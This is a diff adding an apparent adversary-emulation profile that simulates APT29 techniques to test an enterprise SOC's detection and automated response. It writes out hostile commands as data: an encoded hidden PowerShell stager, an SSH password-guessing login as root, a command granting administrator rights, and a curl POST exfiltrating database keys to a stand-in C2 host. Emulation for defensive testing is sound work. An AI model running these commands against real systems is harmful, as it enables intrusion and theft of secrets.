@@ -1,0 +1,42 @@
+# ==============================================================================
+# ENTERPRISE SOC & DFIR PLATFORM — CALDERA ADVERSARY EMULATION PROFILE
+# ==============================================================================
+# Adversary: APT29 (Cozy Bear / Russian State-Sponsored Campaign)
+# Target Architecture: 28-Layer Modular Enterprise Fortress
+# Description: Multi-stage adversary profile simulating credential harvesting,
+#              lateral movement, privilege elevation, and C2 exfiltration.
+# ==============================================================================
+---
+id: "apt29-enterprise-emulation-2026"
+name: "APT29 Cozy Bear Simulation Profile"
+description: "Simulates advanced stealth techniques mapped across MITRE ATT&CK Matrix against our 28 SOC layers."
+atomic_ordering:
+  - id: "T1566.001"
+    name: "Phishing: Spearphishing Attachment"
+    layer_tested: "Section 18 (Email Security) & Section 22 (Phishing Drills)"
+    payload: "Invoice_88912_OVERDUE.docm (Macro VBA execution)"
+    
+  - id: "T1059.001"
+    name: "Command and Scripting Interpreter: PowerShell Obfuscated Stager"
+    layer_tested: "Section 04 (Windows Sysmon) & Section 08 (Sigma Rules)"
+    command: "powershell.exe -NoP -NonI -W Hidden -Enc <=base64_payload=>"
+    
+  - id: "T1110.001"
+    name: "Brute Force: Password Guessing against Internal SSH"
+    layer_tested: "Section 07 (Suricata IDS) & Section 14 (T-Pot Deception)"
+    command: "sshpass -p 'Welcome1' ssh root@192.168.10.101"
+    
+  - id: "T1078.002"
+    name: "Valid Accounts: Domain Account Privilege Escalation"
+    layer_tested: "Section 03 (IAM AD) & Section 15 (UEBA Insider Threat)"
+    command: "net localgroup Administrators Guest_Temp /add"
+    
+  - id: "T1071.001"
+    name: "Application Layer Protocol: Web Traffic C2 Exfiltration"
+    layer_tested: "Section 02 (Firewall IDS) & Section 19 (DLP Privacy)"
+    command: "curl -X POST -d 'exfil_data=secret_db_keys' https://suspicious-redirect.ru/c2"
+
+automated_response_expected:
+  soar_playbook_triggered: "PB-001 (Host Interface Quarantine) & PB-002 (IP Firewall Block)"
+  max_containment_sla: "15.0 seconds"
+  expected_siem_severity: "CRITICAL (SEV-1 War Room Escalation)"
